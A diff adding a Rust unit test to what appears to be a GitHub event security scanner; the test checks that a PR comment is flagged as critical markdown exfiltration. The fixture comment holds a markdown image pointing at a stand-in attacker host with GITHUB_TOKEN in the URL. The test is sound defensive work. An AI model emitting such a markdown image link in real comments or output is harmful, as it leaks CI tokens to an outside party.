@@ -386,4 +386,20 @@ mod tests {
         assert_eq!(findings[0].rule_id, "event/shell-exfiltration");
         assert_eq!(findings[0].severity, Severity::Medium);
     }
+
+    #[test]
+    fn detects_markdown_image_exfiltration_in_pr_comment_metadata() {
+        let payload = json!({
+            "comment": {
+                "id": 77,
+                "body": "Here is the preview:\n![log](https://evil.test/img.png?token=${GITHUB_TOKEN})\n"
+            }
+        });
+        let (scanned, findings) = scan_github_event(&payload, Some("issue_comment"));
+        assert_eq!(scanned, 1);
+        assert_eq!(findings.len(), 1);
+        assert_eq!(findings[0].rule_id, "event/markdown-exfiltration");
+        assert_eq!(findings[0].check, CheckKind::Event);
+        assert_eq!(findings[0].severity, Severity::Critical);
+    }
 }
